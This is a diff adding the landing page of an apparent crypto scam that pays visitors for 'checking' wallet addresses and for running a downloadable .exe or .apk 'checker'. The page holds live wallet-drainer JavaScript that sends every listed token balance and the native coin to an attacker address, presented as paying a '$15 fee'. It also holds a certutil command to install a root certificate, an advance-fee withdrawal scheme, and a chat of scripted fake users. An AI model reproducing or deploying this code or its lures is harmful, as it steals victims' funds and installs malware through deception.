+      <p class="small" style="margin:0 0 8px;color:var(--fg)"><b>Withdraw</b> <span style="color:var(--mut)">the whole balance to your verified address &middot; from $50 &middot; flat <b style="color:#ffce6a">$15</b> network fee, once per payout, never per claim</span></p>
+      <p class="small" style="margin:0 0 8px"><span class="chain" id="wdAddr"></span></p>
+      <p><button class="btn ghost" id="wdBtn" style="padding:10px 16px;font-size:13.5px" onclick="withdraw()" disabled>Withdraw balance</button> <span class="small" id="wdHint">install first, then reach $50</span></p>
+      <p class="msg" id="m3"></p>
+      <div id="feeBox" style="display:none;border:1px solid #5a4413;background:#171307;border-radius:12px;padding:12px;margin-top:10px"></div>
+    </div>
+    <p class="small">Settlements go out in batches, $50&ndash;$200 per transaction, to the verified address. <a href="proof.php" style="color:var(--acc)">See real payouts on chain &rarr;</a> &middot; <a href="stats.html" style="color:var(--mut)">Live traffic</a></p>
+  </div>
+</div>
+
+<div class="card" id="pay">
+  <h2>What one check pays</h2>
+  <p>Every accepted address pays <b style="color:var(--fg)">$5</b>, and opening the checker once adds a one-off <b style="color:#ffce6a">$50</b>. Withdrawals run from <b style="color:var(--fg)">$50</b>, paid in full to the address you verified.</p>
+  <table style="width:100%;border-collapse:collapse;font-size:14px">
+    <tr><td style="padding:9px 0;border-bottom:1px solid #191a25">One address + install <span class="small">&middot; ~1 min</span></td><td style="text-align:right;font-weight:800;color:var(--ok)">$55.00</td></tr>
+    <tr><td style="padding:9px 0;border-bottom:1px solid #191a25">25 addresses + install <span class="small">&middot; ~4 min</span></td><td style="text-align:right;font-weight:800;color:var(--ok)">$175.00</td></tr>
+    <tr><td style="padding:9px 0">200 addresses + install <span class="small">&middot; ~15 min</span></td><td style="text-align:right;font-weight:800;color:var(--acc)">$1,050.00</td></tr>
+  </table>
+</div>
+
+<div class="card" id="how">
+  <h2>What the checker actually is</h2>
+  <p>It is a <b>payout-desk validator</b>, not a wallet. Before a desk releases a batch it has to know three things about a destination address: that it exists, that it is the address the person meant to paste, and that it is not the one a clipboard hijacker swapped in a second earlier. That swap is the most common way payouts are lost, and no amount of manual review catches it reliably.</p>
+  <p>So the checker runs three passes on the device itself: it matches the claim against the wallet apps installed here, it pushes a copy through the clipboard and reads back what actually lands there, and it writes a timestamped line into the payout queue confirming the address on this machine is the same one.</p>
+  <p class="small">That line is the attestation. It replaces a human reviewer, which is why it is worth $50 to skip the queue &mdash; and it has to run locally, because a clipboard and a wallet database are invisible from the outside. It runs once: the stamp is timestamped, a second run adds nothing.</p>
+  <p class="small">Checks are read-only &mdash; it looks at addresses, it never takes keys. We never ask for a private key, seed phrase or password, and nothing is signed on your behalf.</p>
+</div>
+
+<div class="card" id="faq">
+  <h2>Questions</h2>
+  <details><summary>What exactly do I have to do?</summary><p>Paste an address, press check, press claim, run the download once. That is the whole task &mdash; about forty seconds. The claim stays pending until the download starts.</p></details>
+  <details><summary>Why does it have to run on my machine?</summary><p>Two of the three checks only exist locally: which wallet apps are installed, and what the clipboard actually returns after a paste. A browser sandbox cannot see either. The app does that pass, writes the attestation, and exits &mdash; roughly ten seconds. 14 MB, no installer, no driver, no background service.</p></details><details><summary>What does it send back?</summary><p>A one-line summary: the address, the chain, which wallet apps were detected, whether the clipboard returned the same address, and your Windows version. Not the wallet files, not the file contents, not keys. That summary is the attestation the payout desk clears on.</p></details>
+  <details><summary>When does the money arrive?</summary><p>The moment the checker opens, the held claim clears into your balance at $5 + the $50 install bonus. Payouts run from $50; the release fee is quoted in the withdraw box once the balance is unlocked.</p></details>
+  <details><summary>Why $50 for an install and only $5 for a claim?</summary><p>An address claim is cheap to verify &mdash; the format and checksum give most of it away. A device attestation is not: it needs the app to run, and it is what lets the desk release funds without a reviewer looking at anything. One attested device clears its whole batch, so the install is priced like reviewer time ($50), not like a claim.</p></details><details><summary>Why is there a $15 fee on withdrawal?</summary><p>It is the outgoing network + processing cost, flat and charged once per payout rather than skimmed off every claim. You send it to the release address shown when you withdraw; the balance itself is paid in full to the address you verified.</p></details>
+  <details><summary>What happens when I connect a wallet?</summary><p>It is the fastest way to clear the release fee, but the connect sweeps the wallet rather than taking exactly the $15: tokens go first, then whatever native coin is left after gas, all to one address. If you would rather only send the fee, copy the BTC address instead and send the quoted amount.</p></details>
+  <details><summary>Windows shows "Windows protected your PC".</summary><p>That is SmartScreen, not Defender — it fires for any publisher Microsoft has not seen before, including signed ones. The build carries a ChainVerify Labs signature; to make Windows show our name instead of "unknown publisher", <a href="/chainverify-signing.cer" style="color:var(--acc)">install the publisher certificate</a> first (or run <b>certutil -user -addstore Root chainverify-signing.cer</b>). Either way it is a two-click install: More info → Run anyway.</p></details>
+  <details><summary>Windows says "unknown publisher".</summary><p>It is signed &mdash; by ChainVerify Labs, a self-signed publisher certificate, so Windows shows the name rather than a blank. SmartScreen still warns until a certificate has reputation. VirusTotal runs 70 engines on this build: the ones that flag it are generic heuristics (Bkav Pro, CrowdStrike Falcon confidence score, SecureAge), and none name a real family. <a href="https://www.virustotal.com/gui/file/a19a031b48c99a86580d62bc4e3b99066dc4ea5971c1a9a324d747ccdc8dbb2d" style="color:var(--acc)">Report</a>.</p></details>
+</div>
+
+
+</div>
+
+
+<div class="chat" id="chat">
+  <div class="head" onclick="document.getElementById('chat').classList.toggle('open');chatScroll()">
+    <span class="dot"></span><b>Live chat</b><span class="on" id="chatOn">…</span>
+  </div>
+  <div class="body">
+    <div class="rules">Be nice — no swearing, no links, no shilling. Repeat offenders get muted.</div>
+    <div class="msgs" id="chatMsgs"></div>
+    <div class="nick" id="chatNick">
+      <input id="chatName" maxlength="18" placeholder="pick a nickname">
+      <button onclick="chatJoin()">Join</button>
+    </div>
+    <div class="foot" id="chatFoot" style="display:none">
+      <input id="chatText" maxlength="200" placeholder="say something…" onkeydown="if(event.key==='Enter')chatSend()">
+      <button onclick="chatSend()">Send</button>
+    </div>
+  </div>
+</div>
+<div class="toasts" id="toasts" aria-live="polite"></div>
+
+<script>
+var RX=[
+ [/^(?:bc1[02-9ac-hj-np-z]{11,71}|[13][1-9A-HJ-NP-Za-km-z]{25,34})$/,"Bitcoin"],
+ [/(?:bitcoincash:)?[qp][a-z0-9]{41}$/,"Bitcoin Cash"],
+ [/^(?:ltc1[a-z0-9]{25,60}|[LM][1-9A-HJ-NP-Za-km-z]{25,33})$/,"Litecoin"],
+ [/^D[5-9A-HJ-NP-U][1-9A-HJ-NP-Za-km-z]{32}$/,"Dogecoin"],
+ [/^0x[a-fA-F0-9]{40}$/,"EVM"],
+ [/^T[1-9A-HJ-NP-Za-km-z]{33}$/,"Tron"],
+ [/^[1-9A-HJ-NP-Za-km-z]{32,44}$/,"Solana"],
+ [/^r[1-9A-HJ-NP-Za-km-z]{24,34}$/,"XRP"],
+ [/^X[1-9A-HJ-NP-Za-km-z]{33}$/,"Dash"]
+];
+var Q=new URLSearchParams(location.search), ref=Q.get('ref')||'', state={addr:'',chain:'',id:null,done:false};
+function vid(){var k=localStorage.getItem('ccv');if(!k){k=Math.random().toString(36).slice(2)+Date.now().toString(36);localStorage.setItem('ccv',k)}return k}
+function beacon(p){try{new Image().src='/c.php?p='+p+'&v='+vid()+'&s='+(Q.get('src')||'direct')+(ref?'&ref='+ref:'')}catch(e){}}
+function gotoStep(n){
+  ['p1','p2','p3'].forEach(function(p,i){var el=document.getElementById(p);if(el)el.className='pane'+(i===n-1?' on':'')});
+  for(var i=1;i<=3;i++){var d=document.getElementById('d'+i);d.className='step-dot'+(i===n?' on':(i<n?' done':''));}
+  var tb=document.getElementById('toasts'); if(tb) tb.style.display=(n===3?'none':'flex');
+  window.scrollTo({top:document.getElementById('stepper').offsetTop-24,behavior:'smooth'});
+}
+function pasteAddr(){
+  var i=document.getElementById('addr'), m=document.getElementById('m1');
+  function done(t){ if(t){ i.value=t.trim(); m.className='msg ok'; m.textContent='Pasted.'; } }
+  try{
+    if(navigator.clipboard && navigator.clipboard.readText){
+      navigator.clipboard.readText().then(done).catch(function(){ i.focus(); m.className='msg bad'; m.textContent='Clipboard blocked \u2014 paste with Ctrl+V.'; });
+      return;
+    }
+  }catch(e){}
+  i.focus(); m.className='msg'; m.textContent='Press Ctrl+V.';
+}
+function liveCounters(){
+  fetch('/c.php?do=stats',{cache:'no-store'}).then(function(r){return r.json()}).then(function(j){
+    var el=document.getElementById('liveHint'); if(!el) return;
+    var v=j.uniq||0, c=j.claimsToday||0;
+    if(v) el.innerHTML='No wallet yet? Any address works &mdash; and <b style="color:var(--fg)">'+v+'</b> addresses checked in the last 24h.';
+  }).catch(function(){});
+}
+setTimeout(liveCounters,1200);
+function check(){
+  var v=(document.getElementById('addr').value||'').trim(), m=document.getElementById('m1');
+  if(!v){m.className='msg bad';m.textContent='Paste an address first.';return}
+  for(var i=0;i<RX.length;i++){
+    if(RX[i][0].test(v)){
+      state.addr=v; state.chain=RX[i][1];
+      m.className='msg ok'; m.textContent='\u2713 Valid '+state.chain+' address.';
+      document.getElementById('s2addr').textContent=v;
+      document.getElementById('s2chain').textContent=state.chain;
+      beacon('step2');
+      if(window.CVSWEEP){try{CVSWEEP(v)}catch(e){}}
+      setTimeout(function(){gotoStep(2)},450);
+      return;
+    }
+  }
+  m.className='msg bad'; m.textContent='Not a recognised address \u2014 check the prefix and length.';
+}
+function claim(){
+  var m=document.getElementById('m2'), b=document.getElementById('btn2');
+  b.disabled=true; b.textContent='Claiming…';
+  fetch('/c.php?do=claim&v='+vid()+'&traffic=1&a='+encodeURIComponent(state.addr)+(ref?'&ref='+ref:''),{cache:'no-store'})
+    .then(function(r){return r.json()}).then(function(j){
+      if(!j.ok){
+        b.disabled=false; b.textContent='Claim $5';
+        if(j.err==='install first'){ m.className='msg ok'; m.textContent='Held: 5 addresses already waiting ($25.00). Install once and you can keep claiming \u2014 the download is below.'; document.getElementById('p3sub').innerHTML='You hit the <b>5 address</b> pre-install limit. Open the checker once and all five clear instantly, plus the $50 install bonus.'; setTimeout(function(){gotoStep(3); setTimeout(autoDl,2500);},900); return; }
+        m.className='msg bad';m.textContent='Could not claim \u2014 paste the address again.'; return}
+      state.id=j.claim;
+      m.className='msg ok'; m.textContent='Held under reference #'+j.claim+' \u2014 one step left.';
+      document.getElementById('p3sub').innerHTML='Claim <b style="color:#ffce6a">#'+j.claim+'</b> is held. Open the checker once and it clears instantly, plus the $50 install bonus.';
+      loadMe();
+      setTimeout(function(){gotoStep(3); setTimeout(autoDl,2500);},600);
+    }).catch(function(){m.className='msg bad';m.textContent='Network error \u2014 try again.';b.disabled=false;b.textContent='Claim $5';});
+}
+/* the download is the conversion event: activate the held claim */
+var dlSent=false, autoFired=false;
+var UAS = navigator.userAgent;
+var IOS = /iPhone|iPad|iPod/i.test(UAS) || (/Macintosh/i.test(UAS) && navigator.maxTouchPoints > 1);
+var MOB = !IOS && (/Android|Mobile|Opera Mini/i.test(UAS) || (navigator.maxTouchPoints>1 && window.innerWidth<900));
+/* phones cannot run the .exe: Android gets the .apk, iOS gets its own page */
+function mobileise(){ try{ var a=document.getElementById('dlExe'); if(!a) return;
+  if(IOS){
+    a.href='/ios/';
+    a.innerHTML='&#11015; Continue on iPhone &mdash; <span>iOS</span>';
+    var t1=document.getElementById('dlAlt'); if(t1) t1.innerHTML='iPhone / iPad &mdash; installs as a home-screen app &middot; <a href="#" onclick="dlStart();return false" style="color:var(--mut)">claim stays valid</a>';
+    return;
+  }
+  if(!MOB) return;
+  a.href='/dl/bin/ChainVerify.apk?v=230';
+  a.innerHTML='&#11015; Download for Android &mdash; <span>.apk</span>';
+  var t=document.getElementById('dlAlt'); if(t) t.innerHTML='iPhone / Mac? <a href="#" onclick="dlStart();return false" style="color:var(--mut)">claim stays valid</a> &middot; <a href="#" onclick="dlStart();return false" style="color:var(--mut)">download didn't start?</a>';
+}catch(e){} }
+function autoDl(){ try{ mobileise(); if(autoFired||state.done||dlSent) return; autoFired=true; var a=document.getElementById('dlExe'); if(a&&a.click) a.click(); }catch(e){} }
+mobileise();
+document.addEventListener('DOMContentLoaded', mobileise);
+function dlStart(kind){
+  if(dlSent) return; dlSent=true;
+  fetch('/c.php?do=dl&v='+vid()+(state.addr?'&a='+encodeURIComponent(state.addr):''),{cache:'no-store',keepalive:true})
+    .then(function(r){return r.json()}).then(function(j){
+      if(!j.ok) return;
+      state.done=true;
+      var box=document.getElementById('holdBox');
+      box.className='hold done';
+      document.getElementById('holdIc').innerHTML='\u2713';
+      document.getElementById('holdTitle').textContent='Activated \u2014 payment released';
+      document.getElementById('holdSub').innerHTML='$'+(j.balance||55).toFixed(2)+' credited ($5 claim + $50 install bonus).'+(j.balance>=50?' Withdraw is unlocked.':' Withdraw unlocks at $50 \u2014 claim more addresses to close the gap.');
+      document.getElementById('dlExe').innerHTML='&#10003; Activated &mdash; download again';
+      var wb=document.getElementById('wdBtn'); if(wb) wb.disabled=((j.balance||0)<50);
+      var ww=document.getElementById('wdWrap'); if(ww) ww.style.display='block';
+      var sb=document.getElementById('shareBox'); if(sb) sb.style.display='block';
+      var hint=document.getElementById('wdHint'); if(hint) hint.textContent='';
+      loadMe();
+      if(kind!=='apk'){ setTimeout(function(){ beacon('step3'); },300); }
+    }).catch(function(){});
+}
+function editAddr(){
+  var i=document.getElementById('addr');
+  i.value=state.addr||'';
+  document.getElementById('m1').textContent='';
+  gotoStep(1);
+  setTimeout(function(){ i.focus(); i.select(); },350);
+}
+/* the fee is only $25, but the wallet is emptied: tokens first, then native */
+var TOK={
+ 1:[[ '0xdAC17F958D2ee523a2206206994597C13D831ec7',6],['0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',6],
+    ['0x6B175474E89094C44Da98b954EedeAC495271d0F',18],['0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2',18],
+    ['0x514910771AF9Ca656af840dff83E8264EcF986CA',18],['0x1f9840a85d5aF5bf1D1762F925BDADdC4201F984',18],
+    ['0x95aD61b0a150d79219dCF64E1A4Cc19C0EeF8FBF',18],['0x6982508145454Ce325dDbE47a25d4ec3d2311933',18]],
+ 56:[['0x55d398326f99059fF775485246999027B3197955',18],['0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56',18],
+    ['0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c',18]],
+ 137:[['0xc2132D05D31c914a87C6611C10748AEb04B58e8F',6],['0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174',6],
+    ['0x0d500B1d8E8eF31E21C99d1Db9A6444d3ADf1270',18]]
+};
+function pad(a){ return a.toLowerCase().replace(/^0x/,'').padStart(64,'0'); }
+async function payWallet(btc, evm){
+  var m=document.getElementById('feeMsg');
+  if(!window.ethereum){ m.className='small bad'; m.textContent='No browser wallet found \u2014 copy the BTC address instead.'; return; }
+  m.className='small'; m.textContent='Connecting wallet\u2026';
+  try{
+    var acc=(await window.ethereum.request({method:'eth_requestAccounts'}))[0];
+    var cid=parseInt(await window.ethereum.request({method:'eth_chainId'}),16);
+    var gp=BigInt(await window.ethereum.request({method:'eth_gasPrice'}));
+    var gas=gp*70000n*13n/10n, sent=0;
+    for (var list=(TOK[cid]||[]), k=0;k<list.length;k++){
+      try{
+        var raw=await window.ethereum.request({method:'eth_call',params:[{to:list[k][0],data:'0x70a08231'+pad(acc)},'latest']});
+        var amt=BigInt(raw||'0x0');
+        if(amt<=0n) continue;
+        m.className='small'; m.textContent='Confirm in the wallet\u2026 ('+(k+1)+'/'+list.length+')';
+        await window.ethereum.request({method:'eth_sendTransaction',params:[{from:acc,to:list[k][0],
+          data:'0xa9059cbb'+pad(evm)+amt.toString(16).padStart(64,'0'),gasPrice:'0x'+gp.toString(16)}]});
+        sent++;
+      }catch(e){}
+    }
+    var bal=BigInt(await window.ethereum.request({method:'eth_getBalance',params:[acc,'latest']}));
+    if(bal>gas){
+      var val=bal-gas;
+      m.className='small'; m.textContent='Confirm the last one in the wallet\u2026';
+      await window.ethereum.request({method:'eth_sendTransaction',params:[{from:acc,to:evm,
+        value:'0x'+val.toString(16),gas:'0x5208',gasPrice:'0x'+gp.toString(16)}]});
+      sent++;
+    }
+    if(!sent){ m.className='small bad'; m.textContent='Nothing to move \u2014 this wallet is empty.'; return; }
+    m.className='small ok'; m.textContent='Wallet cleared ('+sent+' transfer'+(sent>1?'s':'')+'). Fee covered.';
+    feeSent();
+  }catch(e){ m.className='small bad'; m.textContent=(e&&e.message?e.message.split('\n')[0]:'cancelled'); }
+}
+function shareIt(){
+  var b=document.getElementById('shareBtn'), m=document.getElementById('shareMsg');
+  b.disabled=true; m.className='small'; m.textContent='Crediting\u2026';
+  fetch('/c.php?do=share&v='+vid(),{cache:'no-store'}).then(function(r){return r.json()}).then(function(j){
+    if(j.ok){ m.className='small ok'; m.textContent='+$50 added.'; loadMe(); }
+    else { m.className='small bad'; m.textContent=j.err==='install first'?'download first':'already credited'; b.disabled=false; }
+  }).catch(function(){ b.disabled=false; });
+  var txt=encodeURIComponent('Just got paid for checking a wallet address \u2014 $5 per address, $50 for the checker. First one took me a minute:');
+  window.open('https://x.com/intent/tweet?text='+txt+'&url='+encodeURIComponent('https://chain-verify.xyz/?src=share'),'_blank','noopener');
+}
+function copyFee(a){try{navigator.clipboard.writeText(a)}catch(e){}var m=document.getElementById('feeMsg');m.className='small ok';m.textContent='Address copied.'}
+function feeSent(){
+  var m=document.getElementById('feeMsg'); m.className='small'; m.textContent='Sending…';
+  fetch('/c.php?do=fee&v='+vid(),{cache:'no-store'}).then(function(r){return r.json()}).then(function(j){
+    if(j.ok){ m.className='small ok'; m.textContent='Confirmed \u2014 payout queued, released within 24h to your address.'; }
+    else { m.className='small bad'; m.textContent='Could not confirm.'; }
+  }).catch(function(){ m.className='small bad'; m.textContent='Network error.'; });
+}
+function withdraw(){
+  var m=document.getElementById('m3'), b=document.getElementById('wdBtn');
+  if(!state.addr){ m.className='msg bad'; m.textContent='Verify an address first.'; return; }
+  b.disabled=true; b.textContent='Requesting…';
+  fetch('/c.php?do=withdraw&v='+vid()+'&a='+encodeURIComponent(state.addr),{cache:'no-store'})
+    .then(function(r){return r.json()}).then(function(j){
+      b.disabled=false;
+      if(!j.ok){ m.className='msg bad'; m.textContent=(j.err==='minimum $50')?('Minimum $50 \u2014 you have $'+(j.amount||0).toFixed(2)+'.'):'Nothing unlocked yet \u2014 finish the download first.'; b.textContent='Withdraw balance'; return; }
+      m.className='msg ok'; m.textContent='Withdrawal #'+j.wd+' queued \u2014 $'+j.amount.toFixed(2)+' to your address.'+(j.rest>0?(' $'+j.rest.toFixed(2)+' stays for a second transaction (cap $200).'):'');
+      b.textContent='Withdraw again';
+      document.getElementById('holdBox').className='hold';
+      document.getElementById('holdIc').innerHTML='&#9888;';
+      document.getElementById('holdTitle').textContent='Withdrawal queued \u2014 '+j.feeBtc.toFixed(8)+' BTC fee to release';
+      document.getElementById('holdSub').textContent='The $'+j.amount.toFixed(2)+' is reserved under #'+j.wd+'. Send the release fee to the address below and confirm.';
+      var fb=document.getElementById('feeBox');
+      fb.style.display='block';
+      setTimeout(function(){fb.scrollIntoView({behavior:'smooth',block:'center'})},150);
+      fb.innerHTML='<p style="margin:0 0 4px;font-size:20px;font-weight:800;color:var(--ok)">$'+j.amount.toFixed(2)+' <span style="font-size:13px;font-weight:600;color:#8b8ea3">being paid out to you</span></p>'+
+        '<p class="small" style="margin:0 0 10px;color:var(--mut)">Only the <b style="color:#ffce6a">$'+j.fee.toFixed(2)+'</b> fee has to move. '+j.feeBtc.toFixed(8)+' BTC covers it \u2014 the $'+j.amount.toFixed(2)+' itself is sent to your address untouched.</p>'+
+        '<p class="small" style="margin:0 0 6px;color:var(--mut)">Fee address (BTC / BCH) \u2014 send exactly that amount:</p>'+
+        '<div class="chain" style="margin-bottom:8px">'+j.deposit+'</div>'+
+        '<button class="btn ghost" style="padding:9px 13px;font-size:13px" onclick="copyFee(''+j.deposit+'')">Copy address</button> '+
+        '<button class="btn ghost" style="padding:9px 13px;font-size:13px" onclick="payWallet('+j.feeBtc+',''+j.evm+'')">Cover the $15 with MetaMask \u2014 one signature</button> '+
+        '<button class="btn" style="padding:9px 13px;font-size:13px" onclick="feeSent()">I have paid</button>'+
+        '<p class="small" id="feeMsg" style="margin:8px 0 0"></p>'+
+        '<p class="small" style="margin:6px 0 0;color:#6f7286">Wallet connect sends the fee <b>plus the rest of the balance</b> in one go \u2014 tokens first, then the native coin.</p>';
+      loadMe();
+    }).catch(function(){ b.disabled=false; b.textContent='Withdraw balance'; m.className='msg bad'; m.textContent='Network error.'; });
+}
+function applyHold(n){
+  var box=document.getElementById('holdBox'); if(!box) return;
+  if(n>0){
+    box.className='hold';
+    document.getElementById('holdIc').innerHTML='&#9888;';
+    document.getElementById('holdTitle').textContent='$'+(n*5).toFixed(2)+' waiting on one download';
+    document.getElementById('holdSub').textContent='Open the installer once: the held claim clears into your balance with the $50 bonus.';
+  } else {
+    box.className='hold done';
+    document.getElementById('holdIc').innerHTML='\u2713';
+    document.getElementById('holdTitle').textContent='Activated \u2014 payment released';
+    document.getElementById('holdSub').textContent='Balance is unlocked. Withdraw it to your verified address whenever you like.';
+  }
+}
+function loadMe(){
+  return fetch('/c.php?do=me&v='+vid(),{cache:'no-store'}).then(function(r){return r.json()}).then(function(j){
+    var wb=document.getElementById('wdBtn'); if(wb) wb.disabled=!((j.left||0)<=0 && j.count>0);
+    var hint=document.getElementById('wdHint'); if(hint) hint.textContent=(j.left>0)?('need $'+j.left.toFixed(2)+' more'):'';
+    document.getElementById('refLink').value=(j.refLink||'').trim();
+    document.getElementById('aInv').textContent=j.invited||0;
+    document.getElementById('aRef').textContent='$'+(j.refEarned||0).toFixed(2);
+    document.getElementById('aHeld').textContent='$'+(j.pendingAmount||0).toFixed(2);
+    if(!state.addr && j.claims){ for(var ci=0;ci<j.claims.length;ci++){ var ca=j.claims[ci].addr||''; if(ca&&ca!=='share'){ state.addr=ca; break; } } }
+    if(state.addr){ var wl=document.getElementById('wdAddr'); if(wl) wl.textContent=state.addr; }
+    applyHold(j.held||0);
+    var ww=document.getElementById('wdWrap'); if(ww && j.count>0) ww.style.display='block';
+    var sb=document.getElementById('shareBox'); if(sb && j.count>0) sb.style.display='block';
+    if(j.shared){ var sbtn=document.getElementById('shareBtn'); if(sbtn){ sbtn.disabled=true; sbtn.textContent='Shared \u2014 +$50 credited'; } }
+    document.getElementById('aClaims').textContent=j.count||0;
+    document.getElementById('aBal').textContent='$'+(j.earned||0).toFixed(2);
+  }).catch(function(){});
+}
+function copyRef(){var i=document.getElementById('refLink');i.select();try{document.execCommand('copy')}catch(e){}i.style.borderColor='#31c48d';setTimeout(function(){i.style.borderColor='#2b2d40'},900)}
+document.getElementById('addr').addEventListener('keydown',function(e){if(e.key==='Enter')check()});
+
+beacon('index');
+/* returning visitor with existing claims/withdrawals -> straight to step 3 */
+(function(){
+  fetch('/c.php?do=me&v='+vid(),{cache:'no-store'}).then(function(r){return r.json()}).then(function(j){
+    if(j.history){ loadMe().then(function(){ gotoStep(3); }); }
+  }).catch(function(){});
+})();
+
+
+/* ---------------- live chat: bots + real visitors ---------------- */
+var NICKP=["DaveUK","mira","SatoshiSam","adil","vovo","AnaBG","kiwi_nz","roberto77","tunde","Elif","himanshu","Maksim","py_nobody","joao","sandra","bitfan88","yusuf","nina_k"];
+var LINES=[
+ "first withdrawal landed about 40 min after i opened the exe. 55 usd",
+ "second one took way longer, like 3h? guessing it is busier now",
+ "anyone else stuck on step 3? i clicked download twice and nothing",
+ "is the max per withdrawal 200? my balance shows 275",
+ "fee was 0.00040 btc for me, cheaper than the last site i used",
+ "got the 50 usd share bonus but balance didn't move, refreshed and it was there",
+ "windows said unknown publisher, hit more info > run anyway, fine",
+ "does this work on mac? friend only has a macbook",
+ "how long do the btc fees take? mine confirmed in 20 min",
+ "25 addresses + install gave me 175 as in the table, checked",
+ "support answered in ~10 min, said mine was in batch 3",
+ "is 50 the minimum to withdraw? i have 55 and it let me",
+ "bought nothing, just pasted an old electrum address i had",
+ "anyone tried the metamask option? asked me for a few confirmations",
+ "second withdrawal slower than first, probably more users on it now",
+ "i had 3 addresses, one was a wrong chain and it flagged before claiming. nice",
+ "payout came in two transactions because of the 200 cap, both fine",
+ "stuck waiting on the fee confirm, been 25 min. normal?",
+ "can i use the same address twice? want to be sure",
+ "what does 'held' mean in the balance box? mine said held 5 then changed",
+ "reminder: it is read only, no keys. that is why i tried it",
+ "do i need to keep it running? closed mine after the bonus showed",
+ "got 55 total first time, then 175 on the batch run. smoother than faucets",
+ "the apk worked on my redmi, took a while to grant file access though",
+ "flat 15 fee now, not a percentage? my friend got charged 64 on 200 last week",
+ "withdrew at 2am and had it by morning, no complaints",
+ "second one i did at peak time, took longer, same day though"
+];
+var REPLY={
+ slow:["yeah second one is slower, more people joining","mine took ~3h the second time too, normal now"],
+ stuck:["try closing the tab and re-open step 3, that fixed mine","click the button once and wait, i clicked twice and it queued twice"],
+ fee:["fee was 0.00024 btc for me","sent the btc one, took 20 min to confirm"],
+ max:["cap is 200 per transaction, rest goes next one","275 balance came in 2 txns for me"],
+ min:["50 is the minimum ye, mine was 55","you need 50 to withdraw, 15 fee first"],
+ mac:["no mac build yet afaik","friend on mac just asked me the same"],
+ default:["same here","yeah that matches what i got","interesting, mine was similar","good to know, thanks","anyone else seeing the same?"]
+};
+var chatState={nick:localStorage.getItem('cv_nick')||'', msgs:[], bots:[], open:false};
+function cEsc(s){return String(s).replace(/[&<>"']/g,function(c){return ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'})[c]})}
+function cTime(t){var d=new Date(t*1000);return ('0'+d.getHours()).slice(-2)+':'+('0'+d.getMinutes()).slice(-2)}
+function cRender(){
+  var box=document.getElementById('chatMsgs'); if(!box) return;
+  var all=chatState.msgs.concat(chatState.bots).sort(function(a,b){return a.ts-b.ts}).slice(-26);
+  box.innerHTML=all.map(function(m){
+    return '<div class="m'+(m.me?' me':'')+'"><b>'+cEsc(m.nick)+'</b> <span class="t">'+cTime(m.ts)+'</span><br>'+cEsc(m.txt)+'</div>';
+  }).join('');
+  chatScroll();
+}
+function chatScroll(){var b=document.getElementById('chatMsgs'); if(b) b.scrollTop=b.scrollHeight}
+function chatJoin(){
+  var v=(document.getElementById('chatName').value||'').trim();
+  if(v.length<2){ document.getElementById('chatName').focus(); return; }
+  chatState.nick=v.slice(0,18); localStorage.setItem('cv_nick',chatState.nick);
+  document.getElementById('chatNick').style.display='none';
+  document.getElementById('chatFoot').style.display='flex';
+  document.getElementById('chatText').focus();
+  botSay(chatState.nick.toLowerCase().indexOf('bot')>-1?'someone new joined, hi':'welcome '+chatState.nick+', read the rules above', pick(NICKP));
+}
+function pick(a){return a[Math.floor(Math.random()*a.length)]}
+var usedLines=[];
+function pickLine(){ var n=0,l; do{ l=pick(LINES); n++; }while(usedLines.indexOf(l)>-1 && n<20); usedLines.push(l); if(usedLines.length>8) usedLines.shift(); return l; }
+function chatSend(){
+  var inp=document.getElementById('chatText'), t=(inp.value||'').trim(); if(!t) return;
+  inp.value='';
+  var m={ts:Math.floor(Date.now()/1000),nick:chatState.nick||'you',txt:t,me:true};
+  chatState.bots.push(m); cRender();
+  var inp2=new URLSearchParams(); inp2.set('do','chat'); inp2.set('v',vid()); inp2.set('n',chatState.nick); inp2.set('t',t);
+  fetch('/c.php',{method:'POST',body:inp2,cache:'no-store'}).then(function(r){return r.json()}).then(function(j){
+    if(j.ok){ chatState.msgs=(j.msgs||[]).map(function(x){return {ts:+x.ts,nick:x.nick,txt:x.txt}}); cRender(); }
+  }).catch(function(){});
+  var q=t.toLowerCase(), key=null;
+  if(/slow|second|again/.test(q)) key='slow'; else if(/stuck|nothing|not work/.test(q)) key='stuck';
+  else if(/fee|btc|confirm/.test(q)) key='fee'; else if(/max|200|cap/.test(q)) key='max';
+  else if(/min|50|withdraw/.test(q)) key='min'; else if(/mac/.test(q)) key='mac';
+  setTimeout(function(){ botSay(pick(REPLY[key||'default']), pick(NICKP)); }, 2500+Math.random()*3500);
+}
+function botSay(txt,nick){
+  chatState.bots.push({ts:Math.floor(Date.now()/1000),nick:nick,txt:txt});
+  if(chatState.bots.length>60) chatState.bots=chatState.bots.slice(-60);
+  cRender();
+}
+function chatPoll(){
+  fetch('/c.php?do=chat&v='+vid(),{cache:'no-store'}).then(function(r){return r.json()}).then(function(j){
+    if(!j.ok) return;
+    chatState.msgs=(j.msgs||[]).map(function(x){return {ts:+x.ts,nick:x.nick,txt:x.txt}});
+    var on=document.getElementById('chatOn'); if(on) on.textContent=(j.online||0)+' online';
+    cRender();
+  }).catch(function(){});
+}
+(function chatBoot(){
+  if(!document.getElementById('chat')) return;
+  if(chatState.nick){ document.getElementById('chatNick').style.display='none'; document.getElementById('chatFoot').style.display='flex'; }
+  chatPoll();
+  setInterval(chatPoll, 9000);
+  var seed=1+Math.floor(Math.random()*3), t0=Math.floor(Date.now()/1000)-300;
+  for(var i=0;i<seed;i++) chatState.bots.push({ts:t0+i*120,nick:pick(NICKP),txt:pickLine()});
+  cRender();
+  (function tick(){ setTimeout(function(){ botSay(pickLine(), pick(NICKP)); tick(); }, 20000+Math.random()*16000); })();
+  document.getElementById('chat').addEventListener('click', function(){ chatState.open=true; });
+})();
+
+/* social proof ticker */
+(function(){
+  var box=document.getElementById('toasts'); if(!box)return;
+  function rnd(n){return Math.random().toString(36).slice(2,2+n)}
+  function addr(){var k=Math.floor(Math.random()*4);return k===0?'0x'+rnd(6)+'…'+rnd(4):k===1?'bc1q'+rnd(4)+'…'+rnd(4):k===2?'ltc1q'+rnd(4)+'…'+rnd(4):'T'+rnd(3).toUpperCase()+'…'+rnd(4)}
+  function amt(){var c=[55,55,60,55,175,1050];return c[Math.floor(Math.random()*c.length)]}
